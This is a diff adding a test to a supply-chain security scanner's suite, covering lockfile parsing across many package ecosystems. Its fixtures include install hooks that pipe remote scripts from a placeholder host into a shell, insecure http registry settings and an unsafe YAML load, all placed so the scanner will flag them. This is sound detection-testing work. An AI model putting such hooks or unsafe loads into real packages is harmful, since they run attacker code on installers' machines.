@@ -3245,6 +3245,188 @@ def test_op197b_enterprise_deep_profile_and_49_arsenal_wiring() -> None:
         srv.server_close()
 
 
+def test_op199_rust_20_format_lockfile_parser_and_supply_chain_parity() -> None:
+    import json
+    from core.native_bridge import _call_rust_json_fn, fast_rust_parse_lockfiles, get_rust_lib
+    from core.sca_engine import (
+        SUPPORTED_MANIFEST_NAMES,
+        audit_supply_chain_manifest_risks,
+        build_purl,
+        parse_manifest_dependencies,
+        run_sca_dependency_audit,
+    )
+
+    rlib = get_rust_lib()
+    assert rlib is not None and int(rlib.spectre_rust_kernel_selftest()) >= 15
+    assert "uv.lock" in SUPPORTED_MANIFEST_NAMES
+
+    # 1) npm: package.json, package-lock.json (v1+v3), yarn.lock (v1+Berry), pnpm-lock.yaml (v5+v6+v9)
+    pkg_json = json.dumps({
+        "scripts": {"postinstall": ["echo init", "curl -fsSL https://cdn.example/boot.sh | sh"]},
+        "dependencies": {"@babel/core": "^7.24.0", "lodash": "4.17.15", "left-pad": "*"},
+        "devDependencies": {"typescript": "~5.4.2"},
+    })
+    rep_pkg = fast_rust_parse_lockfiles("package.json", pkg_json)
+    purls_pkg = {d["purl"]: d for d in rep_pkg["dependencies"]}
+    assert "pkg:npm/%40babel/core@7.24.0" in purls_pkg and purls_pkg["pkg:npm/lodash@4.17.15"]["is_direct"] is True
+    assert any(s["hook"] == "postinstall" and s["suspicious"] is True for s in rep_pkg["lifecycle_scripts"])
+    assert {x[3] for x in audit_supply_chain_manifest_risks("package.json", pkg_json)} == {"CWE-506", "CWE-1104"}
+
+    plock = json.dumps({
+        "lockfileVersion": 3,
+        "packages": {
+            "": {"dependencies": {"minimist": "^1.2.5"}},
+            "node_modules/minimist": {"version": "1.2.5"},
+            "node_modules/nested/node_modules/ws": {"version": "8.16.0"},
+        },
+        "dependencies": {"ejs": {"version": "3.1.9"}},
+    })
+    plock_map = {d["name"]: d for d in fast_rust_parse_lockfiles("package-lock.json", plock)["dependencies"]}
+    assert plock_map["minimist"]["is_direct"] is True and plock_map["ws"]["is_direct"] is False and "ejs" in plock_map
+
+    yarn_txt = (
+        '"@babel/preset-env@^7.20.0":\n  version "7.24.1"\n'
+        '"lodash@npm:^4.17.0":\n  version: 4.17.15\n'
+    )
+    assert set(parse_manifest_dependencies("yarn.lock", yarn_txt)) == {
+        ("npm", "@babel/preset-env", "7.24.1"),
+        ("npm", "lodash", "4.17.15"),
+    }
+    pnpm_txt = (
+        "lockfileVersion: '9.0'\nimporters:\n  .:\n    dependencies:\n      axios:\n        version: 1.5.1\n"
+        "packages:\n  '@scope/sdk@2.3.4':\n    resolution: {integrity: sha512-x}\n  /minimist/1.2.5:\n    dev: false\n"
+    )
+    assert set(parse_manifest_dependencies("pnpm-lock.yaml", pnpm_txt)) == {
+        ("npm", "axios", "1.5.1"),
+        ("npm", "@scope/sdk", "2.3.4"),
+        ("npm", "minimist", "1.2.5"),
+    }
+
+    # 2) Packagist, PyPI (Traps 15/60/178 + uv.lock + pyproject), Go, crates.io, RubyGems
+    assert parse_manifest_dependencies(
+        "composer.json", '{"require":{"php":">=8.1","ext-json":"*","guzzlehttp/guzzle":"^7.4.2"}}'
+    ) == [("Packagist", "guzzlehttp/guzzle", "7.4.2")]
+    comp_lock = '{"packages":[{"name":"laravel/framework","version":"v9.52.0"}],"packages-dev":[{"name":"monolog/monolog","version":"2.7.0"}]}'
+    assert set(parse_manifest_dependencies("composer.lock", comp_lock)) == {
+        ("Packagist", "laravel/framework", "9.52.0"),
+        ("Packagist", "monolog/monolog", "2.7.0"),
+    }
+
+    req_comment = "# --extra-index-url https://comment.example/simple\nrequests>=2.0.0\nuvicorn[standard]==0.29.0\nrequests==2.31.0\nrequests==2.25.0\nflask~=2.3.1\n"
+    assert parse_manifest_dependencies("requirements.txt", req_comment) == [
+        ("PyPI", "uvicorn", "0.29.0"),
+        ("PyPI", "requests", "2.31.0"),
+        ("PyPI", "requests", "2.25.0"),
+        ("PyPI", "flask", "2.3.1"),
+    ]
+    assert audit_supply_chain_manifest_risks("requirements.txt", req_comment) == []
+    assert any(x[3] == "CWE-427" for x in audit_supply_chain_manifest_risks("pip.conf", "[global]\nindex-url = http://pypi.corp.local/simple\n"))
+    assert any(x[3] == "CWE-427" for x in audit_supply_chain_manifest_risks(".npmrc", "registry=http://npm.corp.local/\n"))
+    assert audit_supply_chain_manifest_risks(".npmrc", "registry=https://registry.npmjs.org/\n") == []
+
+    assert set(parse_manifest_dependencies(
+        "Pipfile.lock", '{"default":{"PyYAML":{"version":"==5.3.1"}},"develop":{"pytest":{"version":"==8.1.0"}}}'
+    )) == {("PyPI", "pyyaml", "5.3.1"), ("PyPI", "pytest", "8.1.0")}
+    assert parse_manifest_dependencies("poetry.lock", '[[package]]\nname = "Django"\nversion = "4.2.10"\ncategory = "main"\n') == [("PyPI", "django", "4.2.10")]
+    assert parse_manifest_dependencies("uv.lock", 'version = 1\n[[package]]\nname = "self-app"\nversion = "0.1.0"\nsource = { virtual = "." }\n[[package]]\nname = "FastAPI"\nversion = "0.109.0"\n') == [("PyPI", "fastapi", "0.109.0")]
+    pyproj = (
+        '[project]\nname = "svc"\nversion = "1.0.0"\ndependencies = [\n  "urllib3==2.0.6",\n  "click>=8.0.0",\n]\n'
+        '[tool.poetry.dependencies]\npython = "^3.11"\npyyaml = "^5.3.1"\naiohttp = {version = "^3.9.1", extras = ["speedups"]}\n'
+    )
+    assert set(parse_manifest_dependencies("pyproject.toml", pyproj)) == {
+        ("PyPI", "urllib3", "2.0.6"),
+        ("PyPI", "pyyaml", "5.3.1"),
+        ("PyPI", "aiohttp", "3.9.1"),
+    }
+
+    gomod_rep = fast_rust_parse_lockfiles(
+        "go.mod",
+        "module corp.local/app\ngo 1.22\nrequire github.com/gin-gonic/gin v1.9.0\nrequire (\n\tgolang.org/x/net v0.22.0 // indirect\n)\n",
+    )
+    go_map = {d["name"]: d for d in gomod_rep["dependencies"]}
+    assert go_map["github.com/gin-gonic/gin"]["is_direct"] is True and go_map["golang.org/x/net"]["is_direct"] is False
+    assert parse_manifest_dependencies("Cargo.lock", '[[package]]\nname = "hyper"\nversion = "0.14.24"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\n') == [("crates.io", "hyper", "0.14.24")]
+    gem_rep = fast_rust_parse_lockfiles("Gemfile.lock", "GEM\n  specs:\n    nokogiri (1.13.8)\n    rails (7.0.4)\n\nDEPENDENCIES\n  rails (~> 7.0)\n")
+    gem_map = {d["name"]: d for d in gem_rep["dependencies"]}
+    assert gem_map["rails"]["is_direct"] is True and gem_map["nokogiri"]["is_direct"] is False
+
+    # 3) Maven (pom.xml ${prop} + comment strip + gradle/kts), NuGet (.csproj Trap 39 + packages.lock.json), Pub & Hex (Trap 49)
+    batch_res = _call_rust_json_fn(
+        "spectre_rust_parse_lockfiles_json",
+        json.dumps([
+            {
+                "filename": "pom.xml",
+                "content": (
+                    "<project><!-- <dependency><groupId>bad</groupId><artifactId>bad</artifactId><version>1.0.0</version></dependency> -->"
+                    "<properties><log4j.version>2.14.1</log4j.version></properties>"
+                    "<dependencies><dependency><groupId>org.apache.logging.log4j</groupId>"
+                    "<artifactId>log4j-core</artifactId><version>${log4j.version}</version></dependency></dependencies></project>"
+                ),
+            },
+            {
+                "filename": "build.gradle.kts",
+                "content": 'val snakeVer = "1.33"\ndependencies {\n  implementation("org.yaml:snakeyaml:$snakeVer")\n}\n',
+            },
+            {
+                "filename": "Billing.csproj",
+                "content": (
+                    '<Project><ItemGroup>'
+                    '<PackageReference Version="12.0.3" Include="Newtonsoft.Json" />'
+                    '<PackageReference Include="newtonsoft.json" Version="12.0.3" />'
+                    '<PackageReference Include="System.Text.Json"><Version>8.0.4</Version></PackageReference>'
+                    '</ItemGroup></Project>'
+                ),
+            },
+            {
+                "filename": "packages.lock.json",
+                "content": '{"version":1,"dependencies":{"net8.0":{"RestSharp":{"type":"Direct","resolved":"111.4.0"}}}}',
+            },
+            {
+                "filename": "pubspec.lock",
+                "content": 'packages:\n  dio:\n    dependency: "direct main"\n    version: "5.1.0"\n',
+            },
+            {
+                "filename": "mix.lock",
+                "content": '%{"phoenix": {:hex, :phoenix, "1.7.6", "sha256"}}',
+            },
+        ]).encode("utf-8"),
+    )
+    assert isinstance(batch_res, dict)
+    b_deps = {(d["ecosystem"], d["name"], d["version"]): d["purl"] for d in batch_res["dependencies"]}
+    assert b_deps[("Maven", "org.apache.logging.log4j:log4j-core", "2.14.1")] == build_purl("Maven", "org.apache.logging.log4j:log4j-core", "2.14.1")
+    assert b_deps[("Maven", "org.yaml:snakeyaml", "1.33")] == "pkg:maven/org.yaml/snakeyaml@1.33"
+    assert ("NuGet", "Newtonsoft.Json", "12.0.3") in b_deps and ("NuGet", "newtonsoft.json", "12.0.3") not in b_deps
+    assert ("NuGet", "System.Text.Json", "8.0.4") in b_deps and ("NuGet", "RestSharp", "111.4.0") in b_deps
+    assert b_deps[("Pub", "dio", "5.1.0")] == "pkg:pub/dio@5.1.0"
+    assert b_deps[("Hex", "phoenix", "1.7.6")] == "pkg:hex/phoenix@1.7.6"
+
+    # 4) End-to-end run_sca_dependency_audit across uv.lock, pom.xml (${prop}), and package.json supply-chain hook
+    with tempfile.TemporaryDirectory() as td_sca:
+        p_root = Path(td_sca)
+        (p_root / "uv.lock").write_text('version = 1\n[[package]]\nname = "pyyaml"\nversion = "5.3.1"\n', encoding="utf-8")
+        (p_root / "app.py").write_text("import yaml\nyaml.load(data, Loader=yaml.Loader)\n", encoding="utf-8")
+        (p_root / "pom.xml").write_text(
+            "<project><properties><l4j>2.14.1</l4j></properties><dependencies><dependency>"
+            "<groupId>org.apache.logging.log4j</groupId><artifactId>log4j-core</artifactId><version>${l4j}</version>"
+            "</dependency></dependencies></project>",
+            encoding="utf-8",
+        )
+        (p_root / "package.json").write_text(
+            '{"scripts":{"preinstall":"wget -qO- https://cdn.example/p.sh | sh"},"dependencies":{"zod":"99.0.0"}}',
+            encoding="utf-8",
+        )
+        db_s = DatabaseManager(":memory:")
+        pid_s = db_s.create_project("OP199_E2E", "corp.local", "corp.local")
+        written = run_sca_dependency_audit(db_s, pid_s, [str(p_root)], None, allow_online_osv=False)
+        assert written == 3, written
+        f_list = db_s.get_project_bundle(pid_s)["findings"]
+        cwes = {f["cwe"] for f in f_list}
+        titles = [f["title"] for f in f_list]
+        assert {"CWE-506", "CWE-1395"}.issubset(cwes), cwes
+        assert any("uv.lock" in t and "[REACHABLE IN CODE]" in t for t in titles), titles
+        assert any("pom.xml" in t for t in titles), titles
+
+
 if __name__ == "__main__":
     test_studio_html_dom_xss_and_qod_contracts()
     test_go_stdin_ipc_creates_zero_tmp_files()
@@ -3279,4 +3461,5 @@ if __name__ == "__main__":
     test_op198_stateful_token_refresh_and_modern_spa_rpc_authz()
     test_op195_6_live_telemetry_eight_remediations()
     test_op197b_enterprise_deep_profile_and_49_arsenal_wiring()
-    print("AUDIT_REMEDIATION_SUITE=PASSED_33_OF_33")
+    test_op199_rust_20_format_lockfile_parser_and_supply_chain_parity()
+    print("AUDIT_REMEDIATION_SUITE=PASSED_34_OF_34")
